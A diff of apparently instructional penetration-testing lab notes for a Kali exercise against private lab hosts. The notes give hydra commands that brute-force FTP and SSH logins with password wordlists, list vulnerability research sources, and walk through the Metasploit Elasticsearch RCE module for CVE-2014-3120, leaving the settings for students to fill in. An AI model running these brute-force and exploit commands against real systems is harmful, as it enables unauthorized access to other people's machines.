@@ -58,30 +58,53 @@
 * make a targets list
 * IN KALI
 * 	@ root
-* 	echo '10.0.0.10:21' >> targetsFTP.txt
-* 	echo '10.0.0.21:21' >> targetsFTP.txt
-* 	echo '10.0.0.10:22' >> targetsSSH.txt && echo '10.0.0.21:22' >> targetsSSH.txt	
-* 	cat targetsFTP.txt
-* 	cat targetsSSH.txt
+* 		echo '10.0.0.10:21' >> targetsFTP.txt
+* 		echo '10.0.0.21:21' >> targetsFTP.txt
+* 		echo '10.0.0.10:22' >> targetsSSH.txt && echo '10.0.0.21:22' >> targetsSSH.txt	
+* 		cat targetsFTP.txt
+* 		cat targetsSSH.txt
 * you are in /usr/share/seclist (you should see 2 target files)
-* 	ls
+* 		ls
 * Use 1 famous list of passwords & a custom list
 * How long does first take?
-* hydra -L ./Usernames/expsecusers.txt  -P ./Passwords/xato-net-10-million-passwords-100.txt -M targetsFTP.txt ftp
-* hydra -L ./Usernames/expsecusers.txt  -P ./Passwords/expsec-passwords.txt -M targetsFTP.txt ftp	
-* hydra -L ./Usernames/expsecusers.txt  -P ./Passwords/expsec-passwords.txt -M targetsSSH.txt ssh		
+* 		hydra -L ./Usernames/expsecusers.txt  -P ./Passwords/xato-net-10-million-passwords-100.txt -M targetsFTP.txt ftp
+* 		hydra -L ./Usernames/expsecusers.txt  -P ./Passwords/expsec-passwords.txt -M targetsFTP.txt ftp	
+* 		hydra -L ./Usernames/expsecusers.txt  -P ./Passwords/expsec-passwords.txt -M targetsSSH.txt ssh		
 * Who do we get?
 * Document
 * IN Artifact repository Manually (google sheet/ your copy and paste)
 * 	Copy output to Vuln tab (still unconfirmed)
 * 	Reformat
 * !!!done!!!	
-* Vulnerability search
+### Vulnerability search: for three found
+* 	ProFTPD 1.3.5
+* 	Oracle Glassfish Application Server
+* 	wap-wsp
+* Research using:
+* 	https://nvd.nist.gov/vuln/search or https://www.cvedetails.com/
+* 	https://www.exploit-db.com/
+* Document
+* IN Artifact repository Manually (google sheet/ your copy and paste)
+* !!!done!!!
+### Exploit
+* We have SSH so we can do anything. But we are not.
+* Start a SSH instance and escalate priv.
+* IN KALI
+* 	@ root
+* 		ssh -
+* Exploit port 9200
+* IN KALI
+* 	@ msf6>
+* 	? what services have we captured
+* 		services
+* 	? use exploit (CVE-2014-3120)
+* I am not giving you the settings for set ( you must think and apply what you have learned)
+* 		use exploit/multi/elasticsearch/script_mvel_rce
+* 		set RHOST
+* 		set LHOST
+* 		set RPORT
+* 		set LPORT
+* normally we set PAYLOAD  but we are trying to verify exploit only
+* 		run
+* !!!done!!!
 
-* Exploit
-* Well we got SSH so we can do anything.
-* Each account gives us Step in escalation chain:
-* / NIX=Root
-* User accounts have trust/ access to more
-* Switch to unpatched service
-* NET STOP
